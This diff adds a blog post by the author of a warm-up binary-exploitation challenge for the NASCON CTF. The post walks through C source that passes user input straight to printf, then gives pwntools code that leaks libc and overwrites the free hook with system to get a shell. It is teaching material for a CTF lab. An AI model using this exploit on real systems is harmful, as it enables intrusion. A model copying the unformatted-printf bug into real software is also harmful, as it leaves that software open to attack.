@@ -1,0 +1,90 @@
+---
+title: 'NASCON - INTRO'
+date: '2026-02-11'
+tags: ['pwn', 'binary exploitation', 'ctf', 'format string', 'NASCON']
+draft: false
+images: []
+summary: 'The warm-up format string challenge i made for NASCON , leak libc from one printf and overwrite the free hook with system from the other'
+authors: ['default']
+---
+
+## Solution
+
+This was the baby pwn i wrote for NASCON , just to get people comfortable with format strings . lets
+look at the source first
+
+```c
+int main(){
+    char *name=malloc(50);
+    char about[256];
+    printf("What is your name : ");
+    scanf("%50s" , name);
+    printf("Welcome : ");
+    printf(name);                 // <--- first bug
+    printf("\nTell me something interesting about you : ");
+    scanf("%256s" ,about );
+    printf("About : ");
+    printf(about);                // <--- second bug
+    printf("\nProcessing your info ..");
+    free(name);                   // <--- our trigger
+    sleep(1);
+    ...
+}
+```
+
+if you have done format strings before you already see it . both name and about are passed directly
+to printf as the format string instead of printf("%s" , name) . so we got two format string bugs and
+right after them a free(name) . thats basically a free kill .
+
+heres the plan in my head
+
+- use the first printf to leak a libc address (and sneak /bin/sh into the name buffer while we are at
+  it , since name is the thing that gets freed later)
+- use the second printf to do an arbitrary write and overwrite the free hook with system
+- when free(name) runs , it actually calls system("/bin/sh") , sweet
+
+### leaking libc
+
+first we gotta find at what index our input sits on the stack . i just spammed a few %p and found the
+offset , and position 22 was giving me a nice libc pointer . so i send my name as /bin/sh plus a leak
+
+```python
+payload = b'/bin/sh;%22$p'   # /bin/sh goes into name , %22$p leaks libc
+io.sendlineafter(b'name : ' , payload)
+io.recvuntil(b';')
+leak = int(io.recvline() , 16)
+success(f"libc_leak : {hex(leak)} ")
+```
+
+the ; after /bin/sh is just so i have a clean marker to recv until and grab the leaked value . the
+leaked pointer was inside libc , so subtracting its offset gives me the libc base , and from the base
+i can reach system and the free hook
+
+```python
+libc_base = leak - 0x1e94a0        # _IO_file_jumps offset
+system    = libc_base + 0x52290
+free_hook = libc_base + 0x1eee48
+```
+
+### the arbitrary write
+
+now the second printf (about) is our writing primitive . i didnt wanna hand craft the whole %n mess
+so i just let pwntools do it for me with fmtstr_payload . we tell it our input starts at stack index
+8 , and that we want the free hook to hold the address of system
+
+```python
+payload = fmtstr_payload(8 , {free_hook:system})
+io.sendlineafter(b'you : ' , payload)
+io.interactive()
+```
+
+and thats it . the moment the program hits free(name) , glibc checks the free hook , sees our system
+sitting there , and calls system(name) . since name is /bin/sh we drop straight into a shell .
+
+```text
+flag : NASCON{f4k3_pl4c3h0ld3r_fl4g_d0_n0t_subm1t}
+```
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / nascon/intro](https://github.com/HammadAhmedCheema/pwn/tree/main/nascon/intro)
